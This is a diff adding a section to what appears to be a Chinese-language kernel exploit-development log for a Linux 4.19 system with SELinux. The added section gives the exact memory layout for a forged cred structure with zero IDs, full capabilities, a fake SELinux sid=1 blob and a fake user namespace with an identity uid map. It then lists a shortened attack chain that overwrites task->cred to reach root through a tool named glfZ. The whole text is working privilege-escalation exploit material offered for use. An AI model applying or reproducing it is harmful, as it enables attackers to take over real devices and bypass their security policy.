@@ -3591,3 +3591,32 @@ D. 用泄漏地址继续读 cred 字段（user/user_ns@0x60, group_info/security
 E. ./glfZ credstamp（带 D 读到的指针） → 拿到 cred_addr
 F. ./glfZ root  G12_R1_PC_CUR=0x7f0 G12_R1_RIGHT_CRED=1 → [ids] 应变 uid=0
 ```
+
+## A246 ★★★（round 1058）：fake cred 完全自控 ⇒ **不再需要"读"**
+
+### 关键洞察
+```
+getuid() → from_kuid_munged(current_user_ns(), cred->uid)
+         → map_id_up(&ns->uid_map, uid)
+⇒ 如果 cred->user_ns 指向**我们自造的 user_namespace**，且其 uid_map 是 identity 映射，
+   getuid() 就返回 0 —— 完全不需要真实 user_ns/cred 的任何字段！
+（4.19 map_id_up_base：nr_extents<=5 时线性扫 extent[]，命中则 id-lower_first+first）
+```
+
+### 载体布局（264B MCAST 涂层，全自控）
+```
+0x00..0x80  fake cred : usage=0x400、uid/euid/fsuid/gid…=0、securebits=0、
+                        cap_permitted/effective/bset=0x3ffffffffff、
+                        user_ns = base+0x3c60+0x88、security = base+0x3c60+0x80
+0x80..0x88  fake security blob : osid=1 sid=1（SECINITSID_KERNEL）
+0x88..0xC8  fake user_namespace.uid_map : nr_extents=1, extent[0]={first=0,lower_first=0,count=1}
+0xC8..0x108 fake user_namespace.gid_map : 同上
+⇒ getuid() = 0 ✓（gid 同理）；SELinux 侧 sid=1 ⇒ kernel 域放行
+```
+
+### 因此流程大幅缩短
+```
+A CLEAN1 自检 → B 起 credstamp（拿 cred_addr）→ C 一次写 *(task->cred)=cred_addr → [ids] uid=0
+（B/C 之间的"读通道"降级为可选验证，不再是必需）
+新二进制：glf.d4 = 43190ccb
+```
